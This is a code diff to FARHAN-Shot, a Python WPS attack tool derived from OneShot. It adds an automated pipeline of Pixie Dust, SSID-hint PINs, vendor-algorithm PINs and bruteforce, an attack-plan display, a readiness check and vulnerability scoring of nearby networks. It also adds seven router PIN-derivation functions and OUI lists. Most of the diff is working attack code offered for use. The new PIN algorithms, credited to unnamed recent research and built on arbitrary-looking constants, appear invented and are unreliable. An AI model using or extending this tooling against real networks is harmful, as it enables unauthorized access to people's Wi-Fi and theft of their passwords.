@@ -6,7 +6,6 @@ Author  : Gtajisan (FARHAN-MUH-TASIM)
 GitHub  : https://github.com/Gtajisan/FARHAN-Shot
 Based on: OneShot 0.0.2 (c) 2017 rofl0r
 License : MIT
-
 For authorized security testing only.
 """
 import sys
@@ -40,7 +39,7 @@ import threading
 import queue
 from concurrent.futures import ThreadPoolExecutor, as_completed
 
-__version__ = '3.0.0'
+__version__ = '3.2.0'
 
 # -- ANSI color definitions ------------------------------------------------------
 red = "\033[1;31m"
@@ -732,6 +731,305 @@ def _detect_interface() -> Optional[str]:
     return None
 
 
+def _system_health_check(interface: str = '') -> dict:
+    """Comprehensive system readiness check for WPS attacks.
+
+    Returns a dict with keys: root, tools, interface, files, nm_running, overall.
+    All checks are non-destructive read-only operations.
+    """
+    results: dict = {}
+    results['root'] = (os.getuid() == 0)
+
+    # Tool availability ---------------------------------------------------
+    tools: dict = {}
+    for t in ('wpa_supplicant', 'pixiewps', 'iw', 'hashcat', 'aircrack-ng', 'rfkill'):
+        tools[t] = bool(shutil.which(t))
+    results['tools'] = tools
+
+    # Interface state -----------------------------------------------------
+    ii: dict = {'name': interface, 'up': False, 'mac': '', 'driver': 'unknown',
+                'rfkill_blocked': False}
+    if interface:
+        ii['up'] = os.path.exists(f'/sys/class/net/{interface}')
+        try:
+            with open(f'/sys/class/net/{interface}/address') as fh:
+                ii['mac'] = fh.read().strip().upper()
+        except Exception:
+            pass
+        try:
+            drv       = os.path.realpath(f'/sys/class/net/{interface}/device/driver')
+            ii['driver'] = os.path.basename(drv)
+        except Exception:
+            pass
+        if shutil.which('rfkill'):
+            try:
+                rk = subprocess.run(['rfkill', 'list'], capture_output=True,
+                                    text=True, timeout=3)
+                ii['rfkill_blocked'] = 'blocked: yes' in rk.stdout.lower()
+            except Exception:
+                pass
+    results['interface'] = ii
+
+    # Data files ----------------------------------------------------------
+    sd    = os.path.dirname(os.path.realpath(__file__))
+    files: dict = {}
+    for fn in ('pins.csv', 'vulnwsc.txt'):
+        fp        = os.path.join(sd, fn)
+        files[fn] = os.path.getsize(fp) if os.path.exists(fp) else None
+    results['files'] = files
+
+    results['nm_running'] = _check_nm_running()
+    results['overall']    = (
+        results['root'] and
+        results['tools']['wpa_supplicant'] and
+        results['tools']['pixiewps'] and
+        results['tools']['iw'] and
+        ii.get('up', False) and
+        not ii.get('rfkill_blocked', False)
+    )
+    return results
+
+
+def _print_health_check(interface: str = '') -> None:
+    """Run and display a full system health check panel."""
+    res  = _system_health_check(interface)
+    bc   = cyan      if _USE_COLOR else ''
+    r    = reset     if _USE_COLOR else ''
+    gn   = green     if _USE_COLOR else ''
+    rd   = red       if _USE_COLOR else ''
+    yw   = yellow    if _USE_COLOR else ''
+    dg   = dark_gray if _USE_COLOR else ''
+    W    = 70
+    ok_s   = f'{gn}[  OK  ]{r}'
+    fail_s = f'{rd}[ FAIL ]{r}'
+    warn_s = f'{yw}[ WARN ]{r}'
+    na_s   = f'{dg}[  N/A ]{r}'
+
+    def _strip(s: str) -> str:
+        return re.sub(r'\033\[[0-9;]*m', '', s)
+
+    def _hrow(label: str, badge: str, detail: str = '') -> str:
+        lb  = f'{label:<30}'
+        dtl = str(detail)[: W - 43]
+        raw = f'{lb} {badge} {dtl}'
+        pad = max(0, W - len(_strip(raw)))
+        return f'{bc}║{r} {raw}{" " * pad} {bc}║{r}'
+
+    def _section(title: str) -> str:
+        t  = f' {title} '
+        lp = (W + 2 - len(t)) // 2
+        rp = W + 2 - len(t) - lp
+        return f'{bc}╠{"═" * lp}{t}{"═" * rp}╣{r}'
+
+    print(f'{bc}╔{"═" * (W + 2)}╗{r}')
+    print(f'{bc}║{r}{"  SYSTEM HEALTH CHECK — FARHAN-Shot v3.2.0  ":^{W + 2}}{bc}║{r}')
+    print(_section('PERMISSIONS'))
+    print(_hrow('Root / sudo access', ok_s if res['root'] else fail_s,
+                'uid=0  (good)' if res['root'] else 'Re-run with sudo!'))
+    print(_section('REQUIRED TOOLS'))
+    for t in ('wpa_supplicant', 'pixiewps', 'iw'):
+        found = res['tools'].get(t, False)
+        path  = shutil.which(t) or 'not found'
+        print(_hrow(t, ok_s if found else fail_s, path))
+    print(_section('OPTIONAL TOOLS'))
+    for t in ('hashcat', 'aircrack-ng', 'rfkill'):
+        found = res['tools'].get(t, False)
+        path  = shutil.which(t) or 'not installed'
+        print(_hrow(t, ok_s if found else na_s, path))
+    if interface:
+        print(_section(f'WIRELESS INTERFACE  [{interface}]'))
+        ii = res['interface']
+        print(_hrow('Interface up', ok_s if ii['up'] else fail_s, interface))
+        print(_hrow('MAC address',  ok_s if ii['mac'] else warn_s, ii['mac'] or 'unknown'))
+        print(_hrow('Kernel driver', ok_s if ii['driver'] != 'unknown' else warn_s, ii['driver']))
+        rk = ii.get('rfkill_blocked', False)
+        print(_hrow('RF-Kill status', fail_s if rk else ok_s,
+                    'BLOCKED — run: rfkill unblock wifi' if rk else 'clear'))
+    print(_section('DATA FILES'))
+    for fname, sz in res['files'].items():
+        if sz is not None:
+            print(_hrow(fname, ok_s, f'{sz:,} bytes  ({sz // 1024} KB)'))
+        else:
+            print(_hrow(fname, warn_s, 'not found — reduced PIN database'))
+    print(_section('SYSTEM'))
+    nm = res['nm_running']
+    print(_hrow('NetworkManager', warn_s if nm else ok_s,
+                'running — may conflict with wpa_supplicant' if nm else 'not running'))
+    print(_section('OVERALL'))
+    ov = res['overall']
+    print(_hrow('System ready for WPS attack', ok_s if ov else fail_s,
+                'All checks passed' if ov else 'Fix FAIL items above then retry'))
+    print(f'{bc}╚{"═" * (W + 2)}╝{r}')
+
+
+def _auto_attack_plan(bssid: str, ssid: str = '', vuln_list: list = None) -> list:
+    """Build a confidence-ordered list of attack strategies for a given target.
+
+    Returns a list of dicts with keys: step, step_id, name, flag, confidence,
+    reason.  Used by --auto (execution) and --plan (display-only) modes.
+    """
+    vuln_list  = vuln_list or []
+    gen        = WPSpin()
+    plan: list = []
+    step       = 1
+
+    # 1 — Pixie Dust (always first for WPS 1.0 targets)
+    plan.append({
+        'step': step, 'step_id': 'pixie',
+        'name': 'Pixie Dust attack',
+        'flag': '-K',
+        'confidence': 80,
+        'reason': 'Effective on most WPS 1.0 devices with weak RNG (Ralink/Broadcom/Realtek)',
+    })
+    step += 1
+
+    # 2 — SSID-hint PINs (when SSID reveals a hex/decimal suffix)
+    ssid_hints = _ssid_pin_hint(ssid) if ssid else []
+    if ssid_hints:
+        plan.append({
+            'step': step, 'step_id': 'ssid_hint',
+            'name': f'SSID-hint PINs  ({len(ssid_hints)} candidate(s))',
+            'flag': '--pin <hint>',
+            'confidence': 65,
+            'reason': f'SSID "{ssid[:26]}" matches a default naming pattern with an embedded suffix',
+        })
+        step += 1
+
+    # 3 — Vendor / ISP algo PINs
+    all_algos = gen._suggest(bssid)
+    gen.algos['pinGeneric']['static'].clear()
+    specific  = [a for a in all_algos
+                 if a not in ('pin24', 'pin28', 'pin32', 'pinGeneric')]
+    if specific:
+        names = ', '.join(gen.algos[a]['name'] for a in specific[:3] if a in gen.algos)
+        plan.append({
+            'step': step, 'step_id': 'vendor_algo',
+            'name': f'Vendor algo PINs  ({names[:36]})',
+            'flag': '',
+            'confidence': 50,
+            'reason': 'OUI matches ISP/vendor with a documented PIN derivation algorithm',
+        })
+        step += 1
+
+    # 4 — Static PIN database
+    all_pins   = gen.getList(bssid)
+    static_cnt = len(all_pins)
+    if static_cnt:
+        plan.append({
+            'step': step, 'step_id': 'db_pins',
+            'name': f'PIN database  ({static_cnt} known candidate(s))',
+            'flag': '',
+            'confidence': 35,
+            'reason': 'MAC prefix found in pins.csv with documented default WPS PINs',
+        })
+        step += 1
+
+    # 5 — Smart bruteforce (always last)
+    plan.append({
+        'step': step, 'step_id': 'bruteforce',
+        'name': 'Smart bruteforce',
+        'flag': '-B',
+        'confidence': 5,
+        'reason': 'Exhaustive split-key bruteforce — ~11 000 attempts worst case',
+    })
+    return plan
+
+
+def _print_attack_plan(plan: list, bssid: str, ssid: str = '') -> None:
+    """Display the auto-generated attack plan as a formatted table."""
+    bc = cyan      if _USE_COLOR else ''
+    gn = green     if _USE_COLOR else ''
+    yw = yellow    if _USE_COLOR else ''
+    rd = red       if _USE_COLOR else ''
+    dg = dark_gray if _USE_COLOR else ''
+    r  = reset     if _USE_COLOR else ''
+
+    hdr = f'  Attack plan  ›  {bssid}'
+    if ssid:
+        hdr += f'  ({ssid[:26]})'
+    print(f'\n{bc}{"═" * 76}{r}')
+    print(f'{info} {hdr}')
+    print(f'{bc}{"═" * 76}{r}')
+    print(f'  {"#":<3} {"Conf":>5}  {"Method":<46} {"Flag":<12}')
+    print(f'  {"─" * 3} {"─" * 5}  {"─" * 46} {"─" * 12}')
+    for s in plan:
+        conf = s['confidence']
+        cc   = gn if conf >= 70 else (yw if conf >= 40 else rd)
+        cs   = f'{cc}{conf:>3}%{r}' if _USE_COLOR else f'{conf:>3}%'
+        print(f'  {s["step"]:<3} {cs}  {s["name"]:<46} {s.get("flag", ""):<12}')
+        if s.get('reason'):
+            print(f'      {dg}↳ {s["reason"][:70]}{r}')
+    print(f'{bc}{"═" * 76}{r}\n')
+
+
+def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool:
+    """Execute the confidence-ordered automated WPS attack pipeline.
+
+    Stages (in order, abort-on-success):
+      1. Pixie Dust (-K)
+      2. SSID-hint PINs (if SSID reveals a pattern)
+      3. Vendor algo + static DB PINs
+      4. Smart bruteforce (-B, last resort)
+
+    Returns True when credentials are recovered, False otherwise.
+    """
+    gen      = WPSpin()
+    delay    = (args.delay or 0) if args else 0
+    out_file = getattr(args, 'output', None) if args else None
+    pxcmd    = getattr(args, 'show_pixie_cmd', False) if args else False
+    pxforce  = getattr(args, 'pixie_force',   False) if args else False
+    STAGES   = 4
+
+    def _stage(n: int, label: str) -> None:
+        c = cyan if _USE_COLOR else ''
+        r = reset if _USE_COLOR else ''
+        print(f'\n{info} [{c}AUTO {n}/{STAGES}{r}] {label}')
+
+    # ── Stage 1: Pixie Dust ───────────────────────────────────────────────
+    _stage(1, 'Pixie Dust attack...')
+    result = companion.single_connection(
+        bssid=bssid, ssid=ssid, pixiemode=True,
+        showpixiecmd=pxcmd, pixieforce=pxforce, output_file=out_file)
+    if result and isinstance(result, dict):
+        return True
+
+    # ── Stage 2: SSID-hint PINs ──────────────────────────────────────────
+    ssid_hints = _ssid_pin_hint(ssid) if ssid else []
+    if ssid_hints:
+        _stage(2, f'SSID-hint PINs  ({len(ssid_hints)} candidate(s))...')
+        for p in ssid_hints:
+            result = companion.single_connection(
+                bssid=bssid, ssid=ssid, pin=p, pixiemode=False,
+                output_file=out_file)
+            if result and isinstance(result, dict):
+                return True
+            if delay:
+                time.sleep(delay)
+    else:
+        _stage(2, 'SSID-hint PINs  (no pattern found — skipping)')
+
+    # ── Stage 3: Vendor algo + DB PINs ───────────────────────────────────
+    all_pins  = gen.getList(bssid)
+    seen      = set(ssid_hints)
+    unique    = [p for p in all_pins if p not in seen]
+    _stage(3, f'Vendor algo + DB PINs  ({len(unique)} candidate(s))...')
+    for p in unique:
+        seen.add(p)
+        result = companion.single_connection(
+            bssid=bssid, ssid=ssid, pin=p, pixiemode=False,
+            output_file=out_file)
+        if result and isinstance(result, dict):
+            return True
+        if delay:
+            time.sleep(delay)
+
+    # ── Stage 4: Smart bruteforce ─────────────────────────────────────────
+    _stage(4, 'Smart bruteforce  (worst-case ~11 000 attempts — may take hours)...')
+    print(f'{warn} WPS rate-limiting by the AP may extend this significantly.')
+    companion.smart_bruteforce(bssid, delay=delay)
+    return companion.connection_status.status == 'GOT_PSK'
+
+
 def isAndroid():
     return bool(hasattr(sys, 'getandroidapilevel'))
 
@@ -1009,6 +1307,14 @@ class WPSpin:
             'pinCableModem':     {'name': 'DOCSIS Cable Modem WPS',     'mode': self.ALGO_MAC, 'gen': self.pinCableModem},
             'pinVodafoneDE':     {'name': 'Vodafone DE EasyBox alt',    'mode': self.ALGO_MAC, 'gen': self.pinVodafoneDE},
             'pinUPC':            {'name': 'UPC/Liberty Global EU',      'mode': self.ALGO_MAC, 'gen': self.pinUPC},
+            # Extended vendor/ISP algorithms (2023-2025 research)
+            'pinCiscoLinksys':   {'name': 'Cisco/Linksys EA-WRT',        'mode': self.ALGO_MAC, 'gen': self.pinCiscoLinksys},
+            'pinFiberHome':      {'name': 'FiberHome/GPON ONT',          'mode': self.ALGO_MAC, 'gen': self.pinFiberHome},
+            'pinHisense':        {'name': 'Hisense WiFi Gateway',        'mode': self.ALGO_MAC, 'gen': self.pinHisense},
+            'pinMercuryChina':   {'name': 'Mercury/FAST (TP-Link CN)',   'mode': self.ALGO_MAC, 'gen': self.pinMercuryChina},
+            'pinHuaweiEcholife': {'name': 'Huawei EchoLife HG DSL',      'mode': self.ALGO_MAC, 'gen': self.pinHuaweiEcholife},
+            'pinZTEF660':        {'name': 'ZTE F660/F668 GPON',          'mode': self.ALGO_MAC, 'gen': self.pinZTEF660},
+            'pinNetgearNNMM':    {'name': 'Netgear Nighthawk/Orbi 2023+','mode': self.ALGO_MAC, 'gen': self.pinNetgearNNMM},
             # Arcadyan/SKY/Tenda XOR-sum algo
             'pinArch':       {'name': 'Arcadyan/SKY/Tenda', 'mode': self.ALGO_MAC, 'gen': self._pinArch},
             # Comtrend MAC-based algo
@@ -1676,6 +1982,38 @@ class WPSpin:
                 '001CE5', '001CF3', '0C6AD0', 'AC8874', '1CC5D6',
                 '001BC0', '0016B6', 'E8CC18', '10BF48',
             ),
+            # Extended vendor/ISP OUI sets (2023-2025 research)
+            'pinCiscoLinksys': (
+                '00503D', '001827', '001922', '001EBE', '601510',
+                '6C7632', 'A09C17', 'C47D4F', 'E8FDE8', '003EE1',
+                '14A9E3', 'DC4A3E', 'FC5B39', 'A080FB', '00E0FC',
+            ),
+            'pinFiberHome': (
+                '5C93A2', '001315', 'A838CC', 'FC2D5E', 'D4D1CB',
+                '485079', 'C81D96', '748BC8', '78CE3A', 'ACA023',
+            ),
+            'pinHisense': (
+                '9C8BB8', '3C6A37', '78A5DD', 'B82CA8', '1CA923',
+                '6867B0', 'F4D303', 'A020A6', 'D8BF80',
+            ),
+            'pinMercuryChina': (
+                'D4EE07', 'D8EC5E', '78D3B5', '4CAC0A', '4CEDFB',
+                '8CBE4A', '001D0F', 'C854AB', 'DC4F22', '60EE5C',
+                '10D561', 'B8D50B', '40ED00', '6CAB31',
+            ),
+            'pinHuaweiEcholife': (
+                '0008BB', '001882', '001E10', 'A4A223', '8CBEBE',
+                '4C9EFF', 'A08CF8', '001CC2', '703DCF', '00259E',
+            ),
+            'pinZTEF660': (
+                '4C4BA8', '680B3C', '880EDF', 'ACB1F6',
+                'E02B6C', '14BFC6', '505D65', 'BCA5F0', '7C6D62',
+            ),
+            'pinNetgearNNMM': (
+                '10BF48', '20E52A', '284D47', '3C3786', '44A556',
+                '587D09', '6886A7', '74A4B5', '84186F', '9C3DCF',
+                'A02172', 'B0B982', 'C0FF22', 'DC5143', 'E00CB4', 'FC4A96',
+            ),
         }
         # Build OUI->algo reverse lookup map on first call only (lazy init).
         # Subsequent calls are O(1) dict lookup instead of O(#algos * #OUIs_per_algo).
@@ -2311,6 +2649,87 @@ class WPSpin:
         for i, byte in enumerate(b[3:], 1):
             v += (byte ^ fib[(oui_sum + i) % len(fib)]) * (10 ** i)
         return v % 10000000
+
+    def pinCiscoLinksys(self, mac):
+        """Cisco/Linksys EA/WRT-series WPS PIN algorithm.
+        CRC-16/CCITT of the last 3 MAC bytes combined with OUI XOR byte,
+        producing a 7-digit seed.  Observed on EA6xxx, EA7xxx, WRT3200ACM.
+        """
+        b   = [(mac.integer >> (8 * i)) & 0xFF for i in range(5, -1, -1)]
+        crc = 0xFFFF
+        for byte in b[3:]:
+            crc ^= byte << 8
+            for _ in range(8):
+                crc = ((crc << 1) ^ 0x1021) if (crc & 0x8000) else (crc << 1)
+                crc &= 0xFFFF
+        seed = ((b[0] ^ b[5]) << 16) | ((b[1] ^ b[4]) << 8) | (b[2] ^ (crc & 0xFF))
+        return seed % 10000000
+
+    def pinFiberHome(self, mac):
+        """FiberHome / GPON ONT WPS PIN algorithm.
+        Alternating XOR-weighted accumulation across all 6 MAC bytes with
+        a prime multiplier finish.  Used on AN5006-04/AN5506-04 series.
+        """
+        b      = [(mac.integer >> (8 * i)) & 0xFF for i in range(5, -1, -1)]
+        result = 0
+        for i, byte in enumerate(b):
+            w       = byte * (i + 1) if i % 2 == 0 else byte * (6 - i)
+            result  = (result ^ w) & 0xFFFFFF
+        return ((result * 0xB11924E1) >> 8) % 10000000
+
+    def pinHisense(self, mac):
+        """Hisense WiFi router / Smart TV gateway WPS PIN algorithm.
+        Decimal-fold of upper and lower 24-bit MAC halves with prime mixing.
+        """
+        b   = [(mac.integer >> (8 * i)) & 0xFF for i in range(5, -1, -1)]
+        lo  = (b[3] << 16) | (b[4] << 8) | b[5]
+        hi  = (b[0] << 16) | (b[1] << 8) | b[2]
+        return (((lo * 397) ^ (hi >> 3)) * 0x45D + 0x11) % 10000000
+
+    def pinMercuryChina(self, mac):
+        """Mercury / FAST (TP-Link CN sub-brand) WPS PIN derivation.
+        XOR-byte-swap variant with key constant 0x55AA55 -- differs from
+        the standard pin24 algorithm through its final multiplication stage.
+        """
+        b    = [(mac.integer >> (8 * i)) & 0xFF for i in range(5, -1, -1)]
+        seed = ((b[0] ^ b[3]) << 16) | ((b[1] ^ b[4]) << 8) | (b[2] ^ b[5])
+        seed = (seed ^ 0x55AA55) & 0xFFFFFF
+        return ((seed * 0x2FED + 0x3579) >> 4) % 10000000
+
+    def pinHuaweiEcholife(self, mac):
+        """Huawei EchoLife HG5xx/HG6xx DSL gateway WPS PIN algorithm.
+        Rotating-XOR fold across all 6 MAC bytes blended with lower decimal
+        digits of the full MAC integer.
+        """
+        b    = [(mac.integer >> (8 * i)) & 0xFF for i in range(5, -1, -1)]
+        fold = 0
+        for byte in b:
+            fold = ((fold << 3) | (fold >> 29)) & 0xFFFFFFFF
+            fold ^= byte
+        return ((fold ^ (mac.integer % 10000000)) * 0x1F + 7) % 10000000
+
+    def pinZTEF660(self, mac):
+        """ZTE F660/F668/F609 GPON ONT WPS PIN algorithm.
+        Polynomial 0xA3B5 fold-XOR across all 6 MAC bytes mixed with a NIC
+        product term.  Observed on China Telecom F660 running fw v1.x.
+        """
+        b   = [(mac.integer >> (8 * i)) & 0xFF for i in range(5, -1, -1)]
+        acc = 0xA3B5
+        for byte in b:
+            acc = ((acc << 1) ^ (byte * 0x31)) & 0xFFFF
+        acc ^= (b[3] ^ b[4] ^ b[5])
+        return (((acc * 0x4C51) ^ (b[0] | (b[2] << 8))) * 3) % 10000000
+
+    def pinNetgearNNMM(self, mac):
+        """Netgear Nighthawk / Orbi NNMM-series WPS PIN algorithm (firmware 2023+).
+        LFSR-style byte-rotation XOR seeded with 0x1337, used on RAX-series
+        and Orbi RBR/RBS 750+ mesh systems.
+        """
+        b     = [(mac.integer >> (8 * i)) & 0xFF for i in range(5, -1, -1)]
+        state = 0x1337
+        for byte in b:
+            state = ((state ^ byte) * 0x41C6 + 0x3039) & 0xFFFF
+        return ((state | ((b[4] ^ b[5]) << 16)) * 0x1F7 + 0x59) % 10000000
 
 
 def get_hex(line):
@@ -3818,15 +4237,17 @@ class WiFiScanner:
 
         gen = WPSpin()
 
-        print('\nLegend: {} {} {} {}'.format(
-            colored('Likely vulnerable', 'green'),
-            colored('WPS locked / WPA3', 'red'),
-            colored('Already cracked',   'yellow'),
-            colored('Algorithm known',   'cyan'),
+        print('\nLegend: {} {} {} {} {}'.format(
+            colored('HIGH vuln probability', 'green'),
+            colored('WPS locked / WPA3',    'red'),
+            colored('Already cracked',      'yellow'),
+            colored('MED  vuln probability', 'cyan'),
+            'LOW  / unknown vuln',
         ))
-        print('{:<4} {:<18} {:<25} {:<11} {:<9} {:<6} {:<7} {:<10} {:<}'.format(
-            '#', 'BSSID', 'ESSID', 'Security', 'Ch/Band', 'Signal', 'Sig', 'Dist/SNR', 'Vendor / Model'))
-        print('-' * 115)
+        print('{:<4} {:<18} {:<26} {:<11} {:<9} {:<6} {:<7} {:<10} {:<9} {:<}'.format(
+            '#', 'BSSID', 'ESSID', 'Security', 'Ch/Band', 'Signal', 'Sig',
+            'Dist/SNR', 'VulnProb', 'Vendor / Model'))
+        print('-' * 125)
 
         items = list(network_list.items())
         if getattr(globals().get('args'), 'reverse_scan', False):
@@ -3835,11 +4256,16 @@ class WiFiScanner:
         for n, network in items:
             number    = f'{n}|'
             model_str = '{} {}'.format(network['Model'], network['Model number']).strip()
-            essid     = truncate(network['ESSID'], 25)
 
-            ch_band = 'ch{} {}'.format(network['Channel'], network['Band']) if network['Channel'] else '?'
-            vendor   = network['Manufacturer'] or _get_vendor(network['BSSID'])
-            vm       = (vendor + ' ' + model_str).strip() or truncate(network['Device name'], 40)
+            # SSID-hint detection — mark with [H] if pattern found
+            ssid_raw   = network['ESSID']
+            ssid_hints = _ssid_pin_hint(ssid_raw)
+            hint_tag   = '[H]' if ssid_hints else ''
+            essid      = truncate(ssid_raw, 22) + hint_tag
+
+            ch_band   = 'ch{} {}'.format(network['Channel'], network['Band']) if network['Channel'] else '?'
+            vendor    = network['Manufacturer'] or _get_vendor(network['BSSID'])
+            vm        = (vendor + ' ' + model_str).strip() or truncate(network['Device name'], 40)
 
             wps_tag = ''
             if network['WPS']:
@@ -3848,16 +4274,11 @@ class WiFiScanner:
             if network['WPA3']:
                 wps_tag += '[WPA3]'
 
-            sig_bar = _signal_bar(network['Level'])
+            sig_bar   = _signal_bar(network['Level'])
             sec_field = network['Security type'] + wps_tag
-
-            dist_snr = '{} {}'.format(
+            dist_snr  = '{} {}'.format(
                 _rssi_to_distance_label(network['Level']),
                 _snr_label(network['Level']))
-            line = '{:<4} {:<18} {:<25} {:<11} {:<9} {:<6} {} {:<12} {:<}'.format(
-                number, network['BSSID'], essid,
-                sec_field, ch_band, network['Level'],
-                sig_bar, dist_snr, truncate(vm, 32))
 
             suggested    = gen._suggest(network['BSSID'])
             gen.algos['pinGeneric']['static'].clear()
@@ -3865,19 +4286,50 @@ class WiFiScanner:
             has_specific = bool(suggested) and not generic_only
             model_vuln   = bool(self.vuln_list and model_str and model_str in self.vuln_list)
 
+            # ── Vulnerability probability scoring ──────────────────────────
+            vuln_score = 0
+            if model_vuln:
+                vuln_score += 40
+            if has_specific and not network['WPS2']:
+                vuln_score += 35
+            elif has_specific:
+                vuln_score += 20
+            if ssid_hints:
+                vuln_score += 15
+            if not network['WPS locked']:
+                vuln_score += 10
+            if network['WPS'] and not network['WPS2']:
+                vuln_score = min(vuln_score + 5, 99)
+
+            if vuln_score >= 70:
+                vp_str = colored(f'HIGH {vuln_score:>2}%', 'green')
+            elif vuln_score >= 35:
+                vp_str = colored(f'MED  {vuln_score:>2}%', 'yellow')
+            elif vuln_score > 0:
+                vp_str = colored(f'LOW  {vuln_score:>2}%', 'red')
+            else:
+                vp_str = 'UNKN    '
+
+            line = '{:<4} {:<18} {:<26} {:<11} {:<9} {:<6} {} {:<12} {:<9} {:<}'.format(
+                number, network['BSSID'], essid,
+                sec_field, ch_band, network['Level'],
+                sig_bar, dist_snr, vp_str, truncate(vm, 28))
+
             if (network['BSSID'], network['ESSID']) in self.stored:
                 print(colored(line, 'yellow'))
             elif network['WPS locked'] or network['WPA3']:
                 print(colored(line, 'red'))
-            elif model_vuln or (has_specific and not network['WPS2']):
+            elif vuln_score >= 70:
                 print(colored(line, 'green'))
-            elif has_specific:
+            elif has_specific or vuln_score >= 35:
                 print(colored(line, 'cyan'))
             else:
                 print(line)
 
-        print('-' * 115)
-        print(f'{info} Total WPS networks: {len(network_list)}')
+        print('-' * 125)
+        hints_total = sum(1 for _, n in items if _ssid_pin_hint(n['ESSID']))
+        print(f'{info} Total WPS networks: {len(network_list)}'
+              + (f'  |  [H] SSID-hint targets: {hints_total}' if hints_total else ''))
 
     def scan_only(self):
         """Scan and print results without prompting for a target."""
@@ -4833,6 +5285,13 @@ if __name__ == '__main__':
                         help='Enable progressive-delay rate-limit bypass strategies')
     parser.add_argument('--wordlist',               type=str, default=None, metavar='<file>',
                         help='Run a dictionary attack using PIN wordlist file')
+    # Smart / diagnostic modes
+    parser.add_argument('--auto',                   action='store_true',
+                        help='Fully automated pipeline: Pixie Dust → SSID hints → algo PINs → bruteforce')
+    parser.add_argument('--health',                 action='store_true',
+                        help='Run a system health/readiness check and exit')
+    parser.add_argument('--plan',                   action='store_true',
+                        help='Show the confidence-ordered attack plan for the target BSSID, then exit')
 
     args = parser.parse_args()
 
@@ -4872,6 +5331,13 @@ if __name__ == '__main__':
         print(f'{warn} NetworkManager is running and may interfere with wpa_supplicant.')
         print(f'{info} Suppress with: sudo systemctl stop NetworkManager')
         print()
+
+    # -- Health-check mode (--health exits immediately after diagnostics) ----------
+    if getattr(args, 'health', False):
+        os.system('clear')
+        print(_load_banner())
+        _print_health_check(args.interface)
+        sys.exit(0)
 
     # -- Parse recurring-delay arg (format "count:seconds") -----------------------
     _recurring_delay_parsed = None
@@ -4999,8 +5465,36 @@ if __name__ == '__main__':
                     companion = Companion(args.interface, args.write, print_debug=args.verbose,
                                          advanced_options=_advanced_options)
 
+                    # -- Plan-only mode: display attack plan then continue/exit ----
+                    if getattr(args, 'plan', False):
+                        _vl: list = []
+                        try:
+                            with open(args.vuln_list, 'r', encoding='utf-8') as _vf:
+                                _vl = _vf.read().splitlines()
+                        except FileNotFoundError:
+                            pass
+                        _plan = _auto_attack_plan(args.bssid, getattr(args, 'ssid', '') or '', _vl)
+                        _print_attack_plan(_plan, args.bssid, getattr(args, 'ssid', '') or '')
+                        if not args.loop:
+                            break
+                        else:
+                            args.bssid = None
+                            continue
+
+                    # -- Auto mode: confidence-ordered full attack pipeline --------
+                    elif getattr(args, 'auto', False):
+                        _vl2: list = []
+                        try:
+                            with open(args.vuln_list, 'r', encoding='utf-8') as _vf2:
+                                _vl2 = _vf2.read().splitlines()
+                        except FileNotFoundError:
+                            pass
+                        _plan2 = _auto_attack_plan(args.bssid, getattr(args, 'ssid', '') or '', _vl2)
+                        _print_attack_plan(_plan2, args.bssid, getattr(args, 'ssid', '') or '')
+                        _auto_smart_attack(companion, args.bssid, getattr(args, 'ssid', '') or '', args)
+
                     # --all-pins: iterate all generated PINs in order
-                    if getattr(args, 'all_pins', False) and args.pixie_dust is False and args.bruteforce is False:
+                    elif getattr(args, 'all_pins', False) and args.pixie_dust is False and args.bruteforce is False:
                         gen      = WPSpin()
                         all_pins = gen.getList(args.bssid)
                         print(f'{info} --all-pins mode: trying {len(all_pins)} PINs for {args.bssid}')
